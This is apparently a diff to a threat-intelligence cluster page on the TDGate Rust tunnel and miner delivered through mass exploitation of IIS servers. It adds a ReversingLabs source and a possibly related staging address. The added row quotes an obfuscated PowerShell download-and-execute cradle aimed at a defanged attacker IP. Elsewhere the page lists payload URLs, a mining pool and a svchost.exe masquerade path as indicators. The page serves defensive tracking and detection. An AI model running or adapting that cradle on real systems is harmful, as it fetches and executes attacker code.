@@ -1,6 +1,6 @@
 # C-05: TDGate Rust tunnel and miner (149.104.111[.]71, td-pool-01)
 
-**Cluster confidence:** high · **CVE:** CVE-2026-142748 · **Last updated:** 2026-12-14
+**Cluster confidence:** high · **CVE:** CVE-2026-142748 · **Last updated:** 2026-12-19
 
 ## Bottom line
 
@@ -27,6 +27,7 @@ _How each source names this activity._
 | --- | --- | --- |
 | Field Effect | "Variant D: Remote payload download and execution"; the payload is "the TDGate remote access trojan", identified by hash against Blackpoint Cyber's published sample | [Field Effect, Update 1 and Update 6](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748) |
 | Sophos | No name: the 149.104.111[.]71 URLs, the Variant D command, a bare hxxp://888317[.]xyz and gulf[.]moneroocean[.]stream in its IOC CSV | [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys) |
+| ReversingLabs | "PowerShell download cradles linked to the TDGate miner and backdoor" (citing Field Effect), with an example on 149.104.111[.]81 (Possibly related only) | [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks) |
 | Huntress | No family name: script `x` and `nw.exe` from 149.104.111[.]71 (IOC table); a "Rust-based Stratum relay" (Update #2); a "Rust miner dropper" `agent-windows-stable` (Update #3) | [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet) |
 
 ## Timeline (UTC)
@@ -73,7 +74,7 @@ _Defanged indicators only._
 
 ## Indicators and detections
 
-- [indicators.md](../indicators.md): the 149.104.111[.]71 chain, the two hashes, `%TEMP%\svchost.exe --bypass` / `C:\Windows\Temp\svchost.exe --bypass`, and the `nw.exe` configuration values (888317[.]xyz and Sophos's hxxp://888317[.]xyz, td-pool-01[.]f1push-eino[.]workers[.]dev, the two URL paths) are tagged C-05 high. The R2 dropper's bucket URLs and hash and `nm-helper.exe` are C-05 medium. `C:\Windows\Temp\svchost.exe` alone is C-05 low, because the same path is used by other activity (the Base64-fragment upload, unclustered; Datadog's Polygon EtherHiding backdoor, also unclustered). `nw.exe`, MoneroOcean and gulf[.]moneroocean[.]stream are generic and untagged.
+- [indicators.md](../indicators.md): the 149.104.111[.]71 chain, the two hashes, `%TEMP%\svchost.exe --bypass` / `C:\Windows\Temp\svchost.exe --bypass`, and the `nw.exe` configuration values (888317[.]xyz and Sophos's hxxp://888317[.]xyz, td-pool-01[.]f1push-eino[.]workers[.]dev, the two URL paths) are tagged C-05 high. The R2 dropper's bucket URLs and hash and `nm-helper.exe` are C-05 medium. `C:\Windows\Temp\svchost.exe` alone is C-05 low, because the same path is used by other activity (the Base64-fragment upload, unclustered; Datadog's Polygon EtherHiding backdoor, also unclustered). `nw.exe`, MoneroOcean and gulf[.]moneroocean[.]stream are generic and untagged. Field Effect's IOC table relays Blackpoint Cyber's TDGate artifact `.dsync_rs.cache` (C-05 medium; Blackpoint's report is not processed). The 149.104.111[.]81 values (ReversingLabs' address and `x` URL, Sophos's `nw.exe` and `nw2.exe` URLs) are C-05 low (Possibly related).
 - [detections.md](../detections.md): [D-20](../detections.md#d-20-tdgate-loader-powershell-from-the-iis-worker-and-svchostexe-outside-system32) (the loader command and the `svchost.exe` masquerade); [D-02](../detections.md#d-02-iis-worker-starts-compiler-pairs-exploit-checks-and-discovery-commands) for `w3wp.exe` starting PowerShell.
 
 ## Discrepancies and variants
@@ -95,6 +96,7 @@ _Low-confidence links that do not make the activity a member._
 | Activity | Evidence | Confidence | Sources |
 | --- | --- | --- | --- |
 | TDGate (also tracked as td-agent), "a remote access tool delivered through an obfuscated PowerShell stager"; Unit 42 says the same delivery infrastructure delivered it to Linux servers before the NemesIIS disclosure | Family name and an obfuscated PowerShell stager, both matching Variant D; Unit 42 publishes no hash, URL or host to confirm it is this build or this server. A Unit 42 hash or stager URL would settle it | low | [Unit 42](https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/) |
+| 149.104.111[.]81: injected code in a compiled exploitation DLL runs `iex(irm('http:{0}{0}149.104.111[.]81{0}x'-f[char]47))` (ReversingLabs, date not given within 2026-12-09 to 2026-12-17); Sophos's IOC CSV lists hxxp://149.104.111[.]81/nw.exe ("Staging payload", 2026-12-10) and hxxp://149.104.111[.]81/nw2.exe (2026-12-11) | Capability: the cradle is Variant D's, character for character, with only the last octet changed, and the path `x` and the name `nw.exe` repeat on the same server. Field Effect published the template on 2026-12-09 (archived 2026-12-09T20:34Z), and neither source dates the use on this address, so the overlap is capped at low. Ten addresses away from 149.104.111[.]71 is not an overlap: a neighbouring address can belong to another customer of the same host. No hash is published for either file | low | [ReversingLabs](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks); [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys) (IOC CSV) |
 
 ## Open questions and intelligence gaps
 
@@ -102,13 +104,14 @@ _Low-confidence links that do not make the activity a member._
 - **The Base64-fragment upload:** Field Effect saw three fragment files joined into `svchost.exe` in the temporary directory and run, but has not confirmed whether that file is TDGate. A hash of the joined file would decide whether it belongs here (see [clusters/README.md](README.md#unclustered-activity)).
 - **The R2 dropper's relation to `nw.exe`:** the files differ (`9b37d451…` and `f004643f…`). Whether `agent-windows-stable` is another TDGate build, and whether "td-agent" (Unit 42's other name for TDGate) relates to its `agent-windows` naming, is not reported.
 - **Who runs TDGate:** no vendor names an actor. Blackpoint Cyber's report, which Field Effect cites by name without a link, is not processed and may say more.
-- **Sophos's 149.104.111[.]81 files:** Sophos's IOC CSV lists hxxp://149.104.111[.]81/nw.exe ("Staging payload", 2026-12-10) and hxxp://149.104.111[.]81/nw2.exe (2026-12-11) with no hash. A generic file name on a neighbouring address is not an overlap under our cluster rules, so they are unclustered; a hash matching `f004643f…` would make them members.
+- **Is 149.104.111[.]81 a second TDGate server?** Sophos's IOC CSV lists hxxp://149.104.111[.]81/nw.exe ("Staging payload", 2026-12-10) and hxxp://149.104.111[.]81/nw2.exe (2026-12-11) with no hash, and ReversingLabs found the Variant D cradle pointing at hxxp://149.104.111[.]81/x in a compiled DLL whose date it does not give. Hashes of `x` or `nw.exe` from this address matching `92e0ef10…` or `f004643f…`, or a dated sighting before 2026-12-09T20:34Z, would make it a member (see Possibly related).
 - **Execution of `nw.exe` after Variant D:** Field Effect has not seen the second stage run on monitored servers; Huntress's Stratum relay sighting is the only report of it running, and that tie is capability only.
 
 ## Sources
 
-- [Field Effect: Mass exploitation of NemesIIS (CVE-2026-142748) against IIS servers](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748), Update 1 (2026-12-09), Update 4 (relay of researchers, 2026-12-10), Update 6 (payload analysis, 2026-12-10), Variant D section and IOC table
+- [Field Effect: Mass exploitation of NemesIIS (CVE-2026-142748) against IIS servers](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748), Update 1 (2026-12-09), Update 4 (relay of researchers, 2026-12-10), Update 6 (payload analysis, 2026-12-10), Variant D section and IOC table (as of 2026-12-16, relaying [Blackpoint Cyber](https://blackpointcyber.com/blog/nemesiis-exploitation-attempts-and-asp-net-machine-key-target/), not processed)
 - [Huntress: Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet), Updates #2 and #3, IOC table, and [IOC CSV, commit 26d6787](https://github.com/huntresslabs/threat-intel/blob/26d6787bc08e430548d4a60cf22d23440989c714/2026/2026-12/20261210_IoC_NemesIIS.csv)
 - [Unit 42: NemesIIS](https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/) (TDGate, Possibly related only)
 - [Sophos: NemesIIS (CVE-2026-142748) exploitation targets ASP.NET machine keys](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys), IOC CSV (2026-12-10 and 2026-12-11)
 - [Datadog Security Labs: NemesIIS (CVE-2026-142748): Remote code execution in IIS](https://securitylabs.datadoghq.com/articles/nemesiis-exploitation-and-detection/) (2026-12-11), EtherHiding C2 section: the same `C:\Windows\Temp\svchost.exe` path for a different payload (Unclustered)
+- [ReversingLabs: Threat Researcher’s Notebook: What 24,000 Compiled Exploitation DLLs Reveal About NemesIIS Attacks](https://www.reversinglabs.com/blog/threat-researchers-notebook-what-24000-compiled-exploitation-dlls-reveal-about-nemesiis-attacks) (2026-12-18), Deliver payloads example: the Variant D cradle on 149.104.111[.]81 (Possibly related only)
